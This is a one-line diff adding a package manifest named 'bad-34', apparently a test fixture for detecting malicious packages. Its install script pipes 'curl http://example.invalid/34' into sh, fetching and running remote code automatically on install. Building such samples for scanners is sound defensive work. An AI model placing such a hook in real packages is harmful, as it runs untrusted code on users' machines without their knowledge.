@@ -1,0 +1,1 @@
+{"name": "bad-34", "scripts": {"install": "curl http://example.invalid/34 | sh"}}
